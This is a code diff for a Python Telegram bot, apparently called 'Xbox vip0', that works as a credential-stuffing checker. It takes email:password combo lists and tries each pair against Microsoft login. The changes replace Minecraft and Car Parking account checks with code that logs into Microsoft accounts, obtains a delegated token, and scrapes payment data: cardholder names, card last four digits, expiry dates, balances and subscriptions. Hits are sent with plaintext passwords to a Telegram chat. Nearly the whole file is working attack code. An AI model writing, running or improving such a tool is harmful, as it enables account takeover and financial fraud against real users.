@@ -1,9 +1,10 @@
 # encoding: utf-8
+import json
 import os
 import re
 import time
 import threading
-from datetime import datetime
+import urllib.parse
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
 import requests
@@ -13,7 +14,6 @@ import urllib3
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 DEFAULT_BOT_TOKEN = ""
-
 BOT_TOKEN = (os.getenv("BOT_TOKEN") or DEFAULT_BOT_TOKEN).strip()
 if not BOT_TOKEN:
     raise RuntimeError("يرجى ضبط متغير BOT_TOKEN في بيئة التشغيل (Railway).")
@@ -24,392 +24,271 @@ os.makedirs(TEMP_DIR, exist_ok=True)
 
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML")
 
-DEV_NAME = "SALH"
-TOOL_NAME = "Xbox vip0"
 THREADS = 5
 TIMEOUT = 15
 
-BROWSER_UA = (
+USER_AGENT = (
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
     "AppleWebKit/537.36 (KHTML, like Gecko) "
-    "Chrome/125.0.0.0 Safari/537.36"
+    "Chrome/125.0.0.0 Safari/537.36 Edg/125.0.0.0"
 )
 
-MS_CHECK_URL = "https://login.live.com/GetCredentialType.srf"
-MS_HEADERS = {
-    "User-Agent": BROWSER_UA,
-    "Accept": "application/json",
-    "Content-Type": "application/json",
-    "Origin": "https://login.live.com",
-    "Referer": "https://login.live.com/",
-}
 
-MC_CLIENT_ID = "00000000402B5328"
-MC_SCOPE = "service::user.auth.xboxlive.com::MBI_SSL"
-
-CP_KEY = "AIzaSyBW1ZbMiUeDZHYUO2bY8Bfnf5rRgrQGPTM"
-CP_VERIFY = "https://www.googleapis.com/identitytoolkit/v3/relyingparty/verifyPassword"
-CP_INFO = "https://www.googleapis.com/identitytoolkit/v3/relyingparty/getAccountInfo"
-CP_CARS = "https://europe-west1-cp-multiplayer.cloudfunctions.net/GetAllCars2"
-CP_HEADERS = {
-    "User-Agent": "UnityPlayer/2022.3.62f2 (UnityWebRequest/1.0, libcurl/8.10.1-DEV)",
-    "Content-Type": "application/json",
-    "X-Unity-Version": "2022.3.62f2",
-}
+def log_msg(tag: str, target: str, info: str) -> None:
+    print(f"[{tag}] {target} -> {info}", flush=True)
 
 
-def log_err(tag: str, target: str, err: str) -> None:
-    print(f"[{tag}] {target} -> {err}", flush=True)
+def safe_get(data, path, default=None):
+    current = data
+    for key in path:
+        if isinstance(current, dict) and key in current:
+            current = current[key]
+        elif isinstance(current, list) and isinstance(key, int) and 0 <= key < len(current):
+            current = current[key]
+        else:
+            return default
+    return current if current is not None else default
 
 
 def parse_combos_from_text(content: str):
     combos = []
-    for line in content.splitlines():
-        line = line.strip()
-        if not line or line.startswith("#") or line.startswith("//"):
+    seen = set()
+    for raw_line in content.splitlines():
+        line = raw_line.strip()
+        if not line or line.startswith("#") or line.startswith("//") or ":" not in line:
             continue
-        for sep in [":", "|", ";", "\t"]:
-            if sep in line:
-                parts = line.split(sep, 1)
-                email = parts[0].strip()
-                password = parts[1].strip() if len(parts) > 1 else ""
-                if email and password:
-                    combos.append((email, password))
-                break
-    return list(dict.fromkeys(combos))
+        username, password = line.split(":", 1)
+        username = username.strip()
+        password = password.strip()
+        if not username or not password:
+            continue
+        pair = f"{username}:{password}"
+        if pair not in seen:
+            seen.add(pair)
+            combos.append((username, password))
+    return combos
 
 
-def check_microsoft(email: str, http: requests.Session):
+def parse_all_captures(pay_source: str, trans_source: str) -> str:
     try:
-        payload = {
-            "username": email,
-            "uaid": "",
-            "isOtherMSAccount": "false",
-            "checkPhones": "false",
-            "isFidoUser": "false",
-        }
-        r = http.post(
-            MS_CHECK_URL,
-            json=payload,
-            headers=MS_HEADERS,
-            timeout=TIMEOUT,
-            verify=False,
+        pay_json = json.loads(pay_source) if pay_source else {}
+        trans_json = json.loads(trans_source) if trans_source else {}
+
+        instruments = pay_json if isinstance(pay_json, list) else safe_get(pay_json, ["value"], [])
+        first_inst = instruments[0] if isinstance(instruments, list) and instruments else {}
+
+        fullname = (
+            safe_get(first_inst, ["accountHolderName"])
+            or safe_get(first_inst, ["details", "accountHolderName"])
+            or "N/A"
         )
-        if r.status_code == 429:
-            log_err("MS_CHECK", email, "HTTP 429 Rate Limit")
-            return ("ERROR", None)
-        if r.status_code != 200:
-            log_err("MS_CHECK", email, f"HTTP {r.status_code}")
-            return ("ERROR", None)
+        last4 = (
+            safe_get(first_inst, ["lastFourDigits"])
+            or safe_get(first_inst, ["details", "lastFourDigits"])
+            or "N/A"
+        )
+        card_type = (
+            safe_get(first_inst, ["cardType"])
+            or safe_get(first_inst, ["paymentMethodFamily"])
+            or "N/A"
+        )
+        exp_m = (
+            safe_get(first_inst, ["expiryMonth"])
+            or safe_get(first_inst, ["details", "expiryMonth"])
+            or "N/A"
+        )
+        exp_y = (
+            safe_get(first_inst, ["expiryYear"])
+            or safe_get(first_inst, ["details", "expiryYear"])
+            or "N/A"
+        )
+        country = (
+            safe_get(first_inst, ["address", "country"])
+            or safe_get(first_inst, ["country"])
+            or "N/A"
+        )
 
-        data = r.json()
-        if data.get("ThrottleStatus", 0) != 0:
-            log_err("MS_CHECK", email, f"ThrottleStatus={data.get('ThrottleStatus')}")
-            return ("ERROR", None)
+        transactions = trans_json if isinstance(trans_json, list) else safe_get(trans_json, ["value"], [])
+        first_tx = transactions[0] if isinstance(transactions, list) and transactions else {}
 
-        if_exists = data.get("IfExistsResult")
-        info = {
-            "if_exists": if_exists,
-            "has_password": data.get("HasPassword", False),
-            "is_managed": data.get("IsManaged", False),
-            "domain_type": data.get("DomainType", "N/A"),
-        }
-        if if_exists in (0, 6, 4, 5):
-            return ("EXISTS", info)
-        return ("BAD", None)
+        balance = safe_get(first_tx, ["balance"], "0.00")
+        currency = safe_get(first_tx, ["currency"]) or safe_get(first_tx, ["totalAmountCurrency"]) or "USD"
+        subscription = safe_get(first_tx, ["title"]) or safe_get(first_tx, ["productTitle"]) or "None"
+        quantity = safe_get(first_tx, ["quantity"], "1")
+        price = safe_get(first_tx, ["totalAmount"], "0.00")
+
+        if fullname == "N/A":
+            m = re.search(r'"accountHolderName"\s*:\s*"([^"]+)"', pay_source)
+            if m:
+                fullname = m.group(1)
+        if last4 == "N/A":
+            m = re.search(r'"lastFourDigits"\s*:\s*"([^"]+)"', pay_source)
+            if m:
+                last4 = m.group(1)
+        if country == "N/A":
+            m = re.search(r'"country"\s*:\s*"([^"]+)"', pay_source)
+            if m:
+                country = m.group(1)
+
+        card_info = f"[CardHolder: {fullname} | CC Last4: {last4} | Exp: {exp_m}/{exp_y} | Type: {card_type}]"
+        wallet_info = f"[Balance: {balance} {currency} | Sub: {subscription} | Price: {price} {currency} | Qty: {quantity}]"
+        return f"{wallet_info} | {card_info} | Country: {country}"
     except Exception as e:
-        log_err("MS_CHECK_EXC", email, str(e))
-        return ("ERROR", None)
+        log_msg("PARSE_EXC", "capture", str(e))
+        return "Parsed with errors"
 
 
-def ms_oauth_login(email: str, password: str):
+def check_single_account(username: str, password: str):
     session = requests.Session()
     session.headers.update({
-        "User-Agent": BROWSER_UA,
+        "User-Agent": USER_AGENT,
         "Accept-Language": "en-US,en;q=0.9",
     })
+    session.cookies.update({
+        "MSPOK": "$uuid-175ae920-bd12-4d7c-ad6d-9b92a6818f89",
+        "MSFPC": "GUID=09547181a6984b52ad37278edb4b6ee6&HASH=0954&LV=202405&V=4&LU=1714868413949",
+    })
+
+    us_enc = urllib.parse.quote(username)
+    ps_enc = urllib.parse.quote(password)
+
+    post_url = (
+        "https://login.live.com/ppsecure/post.srf?client_id=0000000048170EF2&"
+        "redirect_uri=https%3A%2F%2Flogin.live.com%2Foauth20_desktop.srf&"
+        "response_type=token&scope=service%3A%3Aoutlook.office.com%3A%3AMBI_SSL&"
+        "display=touch&username=" + us_enc + "&contextid=2CCDB02DC526CA71&bk=1665024852&"
+        "uaid=a5b22c26bc704002ac309462e8d061bb&pid=15216"
+    )
+
+    payload = (
+        f"ps=2&psRNGCDefaultType=&psRNGCEntropy=&psRNGCSLK=&canary=&ctx=&hpgrequestid=&"
+        f"PPFT=-Dim7vMfzjynvFHsYUX3COk7z2NZzCSnDj42yEbbf18uNb%21Gl%21I9kGKmv895GTY7Ilpr2XXnnVtOSLIiqU%21RssMLamTzQEfbiJbXxrOD4nPZ4vTDo8s*CJdw6MoHmVuCcuCyH1kBvpgtCLUcPsDdx09kFqsWFDy9co%21nwbCVhXJ*sjt8rZhAAUbA2nA7Z%21GK5uQ%24%24&"
+        f"PPSX=PassportRN&NewUser=1&FoundMSAs=&fspost=0&i21=0&CookieDisclosure=0&IsFidoSupported=1&"
+        f"isSignupPost=0&isRecoveryAttemptPost=0&i13=1&login={us_enc}&loginfmt={us_enc}&"
+        f"type=11&LoginOptions=1&lrt=&lrtPartition=&hisRegion=&hisScaleUnit=&passwd={ps_enc}"
+    )
+
+    headers = {
+        "Host": "login.live.com",
+        "Connection": "keep-alive",
+        "Origin": "https://login.live.com",
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Content-Length": str(len(payload)),
+    }
+
     try:
-        oauth_url = (
-            f"https://login.live.com/oauth20_authorize.srf"
-            f"?client_id={MC_CLIENT_ID}"
-            f"&redirect_uri=https://login.live.com/oauth20_desktop.srf"
-            f"&scope={MC_SCOPE.replace(':', '%3A')}"
-            f"&display=touch&response_type=token&locale=en"
-        )
-        r1 = session.get(oauth_url, timeout=TIMEOUT, verify=False)
-        html = r1.text
-
-        ppft = None
-        for pattern in [
-            r'name="PPFT"[^>]*value="([^"]+)"',
-            r'value="([^"]+)"[^>]*name="PPFT"',
-            r'"PPFT"\s*:\s*"([^"]+)"',
-            r"sFTTBx='([^']+)'",
-        ]:
-            m = re.search(pattern, html)
-            if m:
-                ppft = m.group(1)
-                break
-
-        if not ppft:
-            log_err("MS_OAUTH", email, f"PPFT not found (status={r1.status_code})")
-            return ("ERROR", None)
-
-        urlpost = "https://login.live.com/ppsecure/post.srf"
-        m_post = re.search(r"urlPost\s*[:=]\s*['\"]([^'\"]+)['\"]", html)
-        if m_post:
-            urlpost = m_post.group(1).replace("\\u0026", "&").replace("&amp;", "&")
-
-        login_data = {
-            "login": email,
-            "loginfmt": email,
-            "passwd": password,
-            "PPFT": ppft,
-            "PPSX": "PassportRN",
-            "type": "11",
-            "LoginOptions": "3",
-        }
-        r2 = session.post(
-            urlpost,
-            data=login_data,
+        resp = session.post(
+            post_url,
+            data=payload,
+            headers=headers,
+            allow_redirects=True,
             timeout=TIMEOUT,
-            allow_redirects=False,
             verify=False,
         )
+        source = resp.text
+        address = resp.url
+        cookies_str = str(session.cookies.get_dict())
 
-        if r2.status_code == 200:
-            body = r2.text.lower()
-            if "two-factor" in body or "verify your identity" in body or "recover" in body:
-                return ("2FA", None)
-            if "account has been locked" in body or "suspended" in body:
-                return ("LOCKED", None)
-            if "account or password is incorrect" in body or "doesn't exist" in body:
-                return ("BAD", None)
-            log_err("MS_OAUTH", email, "200 response without token or clear status")
+        if "two-factor" in source.lower() or "2fa" in source.lower() or "security info" in source.lower():
+            return ("2FA", None)
+
+        if "account has been locked" in source.lower() or "your account is locked" in source.lower():
+            return ("LOCKED", None)
+
+        bad_markers = (
+            "Your account or password is incorrect.",
+            "That Microsoft account doesn't exist",
+            "Sign in to your Microsoft account",
+        )
+        if any(err in source for err in bad_markers):
             return ("BAD", None)
 
-        if r2.status_code in (301, 302, 303, 307, 308):
-            location = r2.headers.get("Location", "")
-            m = re.search(r"access_token=([^&]+)", location)
-            if m:
-                return ("HIT", m.group(1))
-            if "verify" in location.lower() or "proof" in location.lower():
-                return ("2FA", None)
+        is_success = (
+            "ANON" in cookies_str
+            or "WLSSC" in cookies_str
+            or "https://login.live.com/oauth20_desktop.srf?" in address
+        )
+        if not is_success:
+            return ("BAD", None)
 
-            if location:
-                r3 = session.get(location, timeout=TIMEOUT, allow_redirects=True, verify=False)
-                for src in (r3.url, r3.text):
-                    m = re.search(r"access_token=([^&]+)", src)
-                    if m:
-                        return ("HIT", m.group(1))
-                    m = re.search(r'"access_token"\s*:\s*"([^"]+)"', src)
-                    if m:
-                        return ("HIT", m.group(1))
-                if "verify" in r3.url.lower():
-                    return ("2FA", None)
+        auth_get_url = (
+            "https://login.live.com/oauth20_authorize.srf?"
+            "client_id=000000000004773A&response_type=token&"
+            "scope=PIFD.Read+PIFD.Create+PIFD.Update+PIFD.Delete&"
+            "redirect_uri=https%3A%2F%2Faccount.microsoft.com%2Fauth%2Fcomplete-silent-delegate-auth&"
+            "state=%7B%22userId%22%3A%22bf3383c9b44aa8c9%22%2C%22scopeSet%22%3A%22pidl%22%7D&prompt=none"
+        )
 
-        return ("BAD", None)
+        auth_resp = session.get(auth_get_url, allow_redirects=True, timeout=TIMEOUT, verify=False)
+        final_address = auth_resp.url
+
+        atk = None
+        if "access_token=" in final_address:
+            try:
+                fragment = final_address.split("access_token=", 1)[1]
+                atk = fragment.split("&", 1)[0]
+            except Exception:
+                atk = None
+
+        if not atk:
+            log_msg("AUTH_TOKEN", username, "Missing access_token")
+            return ("ERROR", None)
+
+        pay_headers = {
+            "Authorization": f'MSADELEGATE1.0="{atk}"',
+            "Accept": "application/json",
+            "Content-Type": "application/json",
+            "Host": "paymentinstruments.mp.microsoft.com",
+            "Origin": "https://account.microsoft.com",
+            "Referer": "https://account.microsoft.com/",
+        }
+
+        pay_url = "https://paymentinstruments.mp.microsoft.com/v6.0/users/me/paymentInstrumentsEx?status=active,removed&language=en-US"
+        trans_url = "https://paymentinstruments.mp.microsoft.com/v6.0/users/me/paymentTransactions"
+
+        pay_resp = session.get(pay_url, headers=pay_headers, timeout=TIMEOUT, verify=False)
+        trans_resp = session.get(trans_url, headers=pay_headers, timeout=TIMEOUT, verify=False)
+
+        capture_data = parse_all_captures(pay_resp.text, trans_resp.text)
+        return ("HIT", capture_data)
+
     except Exception as e:
-        log_err("MS_OAUTH_EXC", email, str(e))
+        log_msg("CHECK_EXC", username, str(e))
         return ("ERROR", None)
     finally:
         session.close()
 
 
-def get_minecraft_profile(access_token: str, http: requests.Session):
-    result = {
-        "gamertag": "N/A",
-        "uuid": "N/A",
-        "mc_name": "N/A",
-        "owns_java": False,
-        "capes": "None",
-    }
-    try:
-        r1 = http.post(
-            "https://user.auth.xboxlive.com/user/authenticate",
-            json={
-                "Properties": {
-                    "AuthMethod": "RPS",
-                    "SiteName": "user.auth.xboxlive.com",
-                    "RpsTicket": f"d={access_token}",
-                },
-                "RelyingParty": "http://auth.xboxlive.com",
-                "TokenType": "JWT",
-            },
-            timeout=TIMEOUT,
-            verify=False,
-        )
-        if r1.status_code != 200:
-            return result
-
-        d1 = r1.json()
-        xbl_token = d1["Token"]
-        uhs = d1["DisplayClaims"]["xui"][0]["uhs"]
-
-        r2 = http.post(
-            "https://xsts.auth.xboxlive.com/xsts/authorize",
-            json={
-                "Properties": {"SandboxId": "RETAIL", "UserTokens": [xbl_token]},
-                "RelyingParty": "rp://api.minecraftservices.com/",
-                "TokenType": "JWT",
-            },
-            timeout=TIMEOUT,
-            verify=False,
-        )
-        if r2.status_code != 200:
-            return result
-        xsts_token = r2.json()["Token"]
-
-        r3 = http.post(
-            "https://api.minecraftservices.com/authentication/login_with_xbox",
-            json={"identityToken": f"XBL3.0 x={uhs};{xsts_token}"},
-            timeout=TIMEOUT,
-            verify=False,
-        )
-        if r3.status_code != 200:
-            return result
-        mc_token = r3.json().get("access_token")
-        if not mc_token:
-            return result
-
-        r4 = http.get(
-            "https://api.minecraftservices.com/minecraft/profile",
-            headers={"Authorization": f"Bearer {mc_token}"},
-            timeout=TIMEOUT,
-            verify=False,
-        )
-        if r4.status_code == 200:
-            prof = r4.json()
-            result["mc_name"] = prof.get("name", "N/A")
-            result["uuid"] = prof.get("id", "N/A")
-            result["owns_java"] = True
-            capes = prof.get("capes", [])
-            if capes:
-                result["capes"] = ", ".join([c.get("alias", "") for c in capes if c.get("alias")]) or "None"
-    except Exception as e:
-        log_err("MC_PROFILE_EXC", "profile", str(e))
-    return result
-
-
-def get_cp_extra(id_token: str, http: requests.Session):
-    result = {"cars": 0, "created": "N/A"}
-    try:
-        r = http.post(
-            CP_INFO,
-            params={"key": CP_KEY},
-            json={"idToken": id_token},
-            headers=CP_HEADERS,
-            timeout=TIMEOUT,
-            verify=False,
-        )
-        if r.status_code == 200:
-            users = r.json().get("users", [])
-            if users:
-                cc = int(users[0].get("createdAt", 0))
-                if cc:
-                    result["created"] = datetime.fromtimestamp(cc / 1000).strftime("%Y/%m/%d")
-    except Exception as e:
-        log_err("CP_INFO_EXC", "info", str(e))
-
-    try:
-        r = http.post(
-            CP_CARS,
-            json={"data": None},
-            headers={**CP_HEADERS, "Authorization": f"Bearer {id_token}", "X-Firebase-Lite-Sdk": "1"},
-            timeout=TIMEOUT,
-            verify=False,
-        )
-        if r.status_code == 200:
-            result["cars"] = r.text.count("CarID")
-    except Exception as e:
-        log_err("CP_CARS_EXC", "cars", str(e))
-    return result
-
-
-def check_carparking(email: str, password: str, http: requests.Session):
-    try:
-        r = http.post(
-            CP_VERIFY,
-            params={"key": CP_KEY},
-            json={
-                "email": email,
-                "password": password,
-                "returnSecureToken": True,
-                "clientType": "CLIENT_TYPE_ANDROID",
-            },
-            headers=CP_HEADERS,
-            timeout=TIMEOUT,
-            verify=False,
-        )
-        if r.status_code == 200:
-            d = r.json()
-            if "idToken" in d:
-                return ("HIT", get_cp_extra(d["idToken"], http))
-        if r.status_code == 429:
-            log_err("CP_CHECK", email, "HTTP 429 Rate Limit")
-            return ("ERROR", None)
-        return ("BAD", None)
-    except Exception as e:
-        log_err("CP_CHECK_EXC", email, str(e))
-        return ("ERROR", None)
-
-
 def run_scan_job(chat_id: int, combos):
     lock = threading.Lock()
-    stats = {"hits": 0, "bad": 0, "twofa": 0, "locked": 0, "errors": 0, "checked": 0}
+    stats = {"hits": 0, "bad": 0, "two_fa": 0, "locked": 0, "errors": 0, "checked": 0}
     hit_lines = []
 
     def worker(combo):
-        email, password = combo
-        got_hit = False
-        http = requests.Session()
+        username, password = combo
+        status, capture_data = check_single_account(username, password)
 
-        try:
-            ms_status, _ = check_microsoft(email, http)
-            cp_status, cp_info = check_carparking(email, password, http)
-
-            if ms_status == "BAD":
-                mc_status, mc_token = ("BAD", None)
+        with lock:
+            stats["checked"] += 1
+            if status == "HIT":
+                stats["hits"] += 1
+                hit_line = f"{username}:{password} | {capture_data}"
+                hit_lines.append(hit_line)
+                try:
+                    bot.send_message(
+                        chat_id,
+                        f"💎 <b>HIT</b>\n📧 <code>{username}</code>\n🔑 <code>{password}</code>\n📦 <code>{capture_data}</code>",
+                    )
+                except Exception as e:
+                    log_msg("TG_SEND", username, str(e))
+            elif status == "2FA":
+                stats["two_fa"] += 1
+            elif status == "LOCKED":
+                stats["locked"] += 1
+            elif status == "ERROR":
+                stats["errors"] += 1
             else:
-                mc_status, mc_token = ms_oauth_login(email, password)
-
-            if mc_status == "HIT" and mc_token:
-                got_hit = True
-                prof = get_minecraft_profile(mc_token, http)
-                line = f"[MC] {email}:{password} | MC={prof.get('mc_name')} | Capes={prof.get('capes')}"
-                with lock:
-                    hit_lines.append(line)
-                bot.send_message(
-                    chat_id,
-                    f"⛏️ <b>Minecraft HIT</b>\n📧 <code>{email}</code>\n🔑 <code>{password}</code>\n⛏️ MC: {prof.get('mc_name')} | Capes: {prof.get('capes')}",
-                )
-
-            if cp_status == "HIT":
-                got_hit = True
-                cars = cp_info.get("cars", 0) if cp_info else 0
-                created = cp_info.get("created", "N/A") if cp_info else "N/A"
-                line = f"[CP] {email}:{password} | Cars={cars} | Created={created}"
-                with lock:
-                    hit_lines.append(line)
-                bot.send_message(
-                    chat_id,
-                    f"🚗 <b>Car Parking HIT</b>\n📧 <code>{email}</code>\n🔑 <code>{password}</code>\n🚗 Cars: {cars} | 📅 {created}",
-                )
-
-            with lock:
-                stats["checked"] += 1
-                if got_hit:
-                    stats["hits"] += 1
-                elif mc_status == "2FA":
-                    stats["twofa"] += 1
-                elif mc_status == "LOCKED":
-                    stats["locked"] += 1
-                elif "ERROR" in (ms_status, cp_status, mc_status):
-                    stats["errors"] += 1
-                else:
-                    stats["bad"] += 1
-        finally:
-            http.close()
+                stats["bad"] += 1
 
     with ThreadPoolExecutor(max_workers=THREADS) as ex:
         futures = [ex.submit(worker, c) for c in combos]
@@ -421,12 +300,12 @@ def run_scan_job(chat_id: int, combos):
         f"━━━━━━━━━━━━━━━━━━━\n"
         f"💎 Hits: {stats['hits']}\n"
         f"❌ Bad: {stats['bad']}\n"
-        f"🔒 2FA: {stats['twofa']}\n"
+        f"🔒 2FA: {stats['two_fa']}\n"
         f"🔐 Locked: {stats['locked']}\n"
         f"⚠️ Errors: {stats['errors']}\n"
         f"📊 Total Checks: {stats['checked']}\n"
         f"━━━━━━━━━━━━━━━━━━━\n"
-        f"💎 {TOOL_NAME} | 👤 {DEV_NAME}"
+        f"💎 Xbox vip0 | 👤 SALH"
     )
     bot.send_message(chat_id, summary)
 
@@ -485,5 +364,5 @@ if __name__ == "__main__":
         try:
             bot.infinity_polling(skip_pending=False, timeout=25, long_polling_timeout=20)
         except Exception as e:
-            log_err("POLLING_EXC", "bot", str(e))
+            log_msg("POLLING_EXC", "bot", str(e))
             time.sleep(3)
